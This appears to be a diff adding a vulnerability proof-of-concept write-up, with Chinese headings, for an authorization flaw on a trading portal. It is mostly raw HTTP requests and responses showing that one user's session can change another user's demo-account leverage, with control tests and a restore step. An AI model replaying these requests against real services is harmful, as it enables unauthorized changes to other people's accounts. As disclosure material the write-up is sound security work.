@@ -1,0 +1,57 @@
+#### 1) 登录（actor）取 xtoken
+POST /hgw/auth-api/login/customer/pc/to_login HTTP/2
+Host: myaccount.<target>
+x-source: <HS256 JWT {"iss":"pc","b":"STAR","ct":<ms>,"iat":<s>}>
+x-response-format: pc
+Content-Type: application/json
+
+{"email":"<ACTOR_EMAIL>","loginMode":"EMAILPASSWORD","passwordLogin":"<MD5>","utc":<ms>}
+
+=> HTTP 200 {"code":200,"data":{"xtoken":"eyJhbGciOiJSUzI1NiJ9....sub=3838032..."}}
+
+#### 2) 取 actor 名下 demo（基线：列表里没有受害 demo 号）
+POST /hgw/account-api/bsn/account/getWebHomeAccountDemos HTTP/2
+Host: myaccount.<target>
+xtoken: <ACTOR_XTOKEN>
+Content-Type: application/json
+
+{}
+
+=> HTTP 200 {"code":200,"data":[{"accNum":"1610126074","leverage":500,"dataSourceId":840,...}]}
+   # 不含 1610126079
+
+#### 3) 跨账号写（用 actor 会话写他人 demo）
+POST /hgw/account-api/bsn/leverage/updateLeverageDemo HTTP/2
+Host: myaccount.<target>
+xtoken: <ACTOR_XTOKEN>
+Content-Type: application/json
+
+{"currentLeverage":500,"metaTraderLogin":1610126079,"newLeverage":400,"mt4_datasource_id":840}
+
+=> HTTP 200 {"code":200,"msg":"Success","data":0}
+
+#### 4) 受害账号自己登录后回读（值已被改）
+POST /hgw/auth-api/login/customer/pc/to_login
+{"email":"<VICTIM_EMAIL>","loginMode":"EMAILPASSWORD","passwordLogin":"<MD5>","utc":<ms>}
+=> xtoken(sub=3838053)
+
+POST /hgw/account-api/bsn/account/getWebHomeAccountDemos
+xtoken: <VICTIM_XTOKEN>
+
+{}
+=> HTTP 200 {"code":200,"data":[{"accNum":"1610126079","leverage":400,"equity":10000.0,...}]}
+   # 写前基线 500 → 现在 400
+
+#### 5) 自写自读闭环（正对照，actor 自己的 demo）
+{"currentLeverage":500,"metaTraderLogin":1610126074,"newLeverage":400,"mt4_datasource_id":840} -> 200 data:0 ; 回读 leverage=400
+{"currentLeverage":400,"metaTraderLogin":1610126074,"newLeverage":500,"mt4_datasource_id":840} -> 200 data:0 ; 回读 leverage=500
+
+#### 6) 存在性阴性对照（合成号）
+{"currentLeverage":500,"metaTraderLogin":1619999999,"newLeverage":400,"mt4_datasource_id":840}
+=> HTTP 500 {"code":500,"msg":"system busy"}
+# 结论：查存在性，不查属主
+
+#### 7) RESTORE（受害自己写回并回读，必做）
+POST /hgw/account-api/bsn/leverage/updateLeverageDemo  (xtoken = VICTIM)
+{"currentLeverage":400,"metaTraderLogin":1610126079,"newLeverage":500,"mt4_datasource_id":840}
+=> 200 data:0 ; getWebHomeAccountDemos 回读 leverage=500
